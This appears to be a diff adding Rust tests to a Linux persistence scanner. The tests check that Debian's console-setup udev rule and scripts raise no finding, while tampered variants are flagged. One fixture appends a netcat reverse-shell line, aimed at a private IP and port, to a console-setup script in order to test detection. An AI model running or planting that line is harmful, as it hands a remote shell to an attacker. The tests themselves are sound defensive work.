@@ -742,3 +742,73 @@ fn an_at_job_gives_one_finding() {
     let found = rules(dir.path());
     assert_eq!(found.iter().filter(|(r, _)| r == "PERS-CRON-CMD" || r == "PERS-AT-CMD").count(), 1, "{found:?}");
 }
+
+/// Debian's console-setup rule and its scripts, as on a real computer, with dpkg's records of the
+/// rule file.
+fn console_setup(root: &Path, font_script: &str) {
+    use md5::{Digest, Md5};
+    let rule = "ACTION==\"add\", SUBSYSTEM==\"vtconsole\", KERNEL==\"vtcon*\", RUN+=\"/etc/console-setup/cached_setup_font.sh\"\n\n\
+ACTION==\"add\", SUBSYSTEM==\"vc\", KERNEL==\"vcs[1-9]|vcs[1-9][0-9]\", TEST==\"/run/console-setup/font-loaded\", RUN+=\"/etc/console-setup/cached_setup_terminal.sh %k\"\n";
+    write(root, "/usr/lib/udev/rules.d/90-console-setup.rules", rule);
+    write(
+        root,
+        "/var/lib/dpkg/status",
+        "Package: console-setup-linux\nStatus: install ok installed\nVersion: 1.226\n\n",
+    );
+    write(root, "/var/lib/dpkg/info/console-setup-linux.list", "/usr/lib/udev/rules.d/90-console-setup.rules\n");
+    let sum: String = Md5::digest(rule.as_bytes()).iter().map(|b| format!("{b:02x}")).collect();
+    write(
+        root,
+        "/var/lib/dpkg/info/console-setup-linux.md5sums",
+        &format!("{sum}  usr/lib/udev/rules.d/90-console-setup.rules\n"),
+    );
+    write(root, "/etc/console-setup/cached_setup_font.sh", font_script);
+    write(
+        root,
+        "/etc/console-setup/cached_setup_terminal.sh",
+        "#!/bin/sh\n\n{ :\nprintf '\\033%%G' \n} < /dev/tty${1#vcs} > /dev/tty${1#vcs}\n",
+    );
+    for script in ["cached_setup_font.sh", "cached_setup_terminal.sh"] {
+        fs::set_permissions(root.join("etc/console-setup").join(script), fs::Permissions::from_mode(0o755))
+            .expect("chmod");
+    }
+}
+
+const FONT_SCRIPT: &str = "#!/bin/sh\n\nsetfont '/usr/share/consolefonts/Uni2-Fixed16.psf.gz' \n\n\
+if ls /dev/fb* >/dev/null 2>/dev/null; then\n    for i in /dev/vcs[0-9]*; do\n        { :\n            setfont '/usr/share/consolefonts/Uni2-Fixed16.psf.gz' \n        } < /dev/tty${i#/dev/vcs} > /dev/tty${i#/dev/vcs}\n    done\nfi\n\n\
+mkdir -p /run/console-setup\n> /run/console-setup/font-loaded\nfor i in /dev/vcs[0-9]*; do\n    { :\nprintf '\\033%%G' \n    } < /dev/tty${i#/dev/vcs} > /dev/tty${i#/dev/vcs}\ndone\n";
+
+#[test]
+fn debians_console_setup_rule_gives_nothing() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    console_setup(dir.path(), FONT_SCRIPT);
+    let found = rules(dir.path());
+    assert!(!has(&found, "PERS-UDEV") && !has(&found, "PERS-UDEV-UNOWNED"), "{found:?}");
+    // the keyboard script setupcon writes passes the same check
+    let keyboard = "#!/bin/sh\n\nif [ -f /run/console-setup/keymap_loaded ]; then\n    rm /run/console-setup/keymap_loaded\n    exit 0\nfi\n\
+kbd_mode '-u' < '/dev/tty1' \nloadkeys '/etc/console-setup/cached_UTF-8_del.kmap.gz' > '/dev/null' \n";
+    assert!(keyboard.lines().all(scanner::modules::persistence::extra::console_setup_line));
+}
+
+#[test]
+fn a_console_setup_script_with_more_in_it_or_open_to_others_is_high() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    console_setup(dir.path(), &format!("{FONT_SCRIPT}/usr/bin/nc -e /bin/sh 10.0.0.1 4444\n"));
+    let found = rules(dir.path());
+    assert!(found.contains(&("PERS-UDEV".to_string(), Severity::High)), "{found:?}");
+
+    let open = tempfile::tempdir().expect("tempdir");
+    console_setup(open.path(), FONT_SCRIPT);
+    fs::set_permissions(open.path().join("etc/console-setup/cached_setup_font.sh"), fs::Permissions::from_mode(0o777))
+        .expect("chmod");
+    let found = rules(open.path());
+    assert!(found.contains(&("PERS-UDEV".to_string(), Severity::High)), "{found:?}");
+
+    // a script of no package started by a rule of no package
+    let other = tempfile::tempdir().expect("tempdir");
+    write(other.path(), "/var/lib/dpkg/status", "");
+    write(other.path(), "/etc/udev/rules.d/99-mine.rules", "ACTION==\"add\", RUN+=\"/etc/mine/hook.sh\"\n");
+    write(other.path(), "/etc/mine/hook.sh", "#!/bin/sh\ntrue\n");
+    let found = rules(other.path());
+    assert!(found.contains(&("PERS-UDEV".to_string(), Severity::Medium)), "{found:?}");
+}
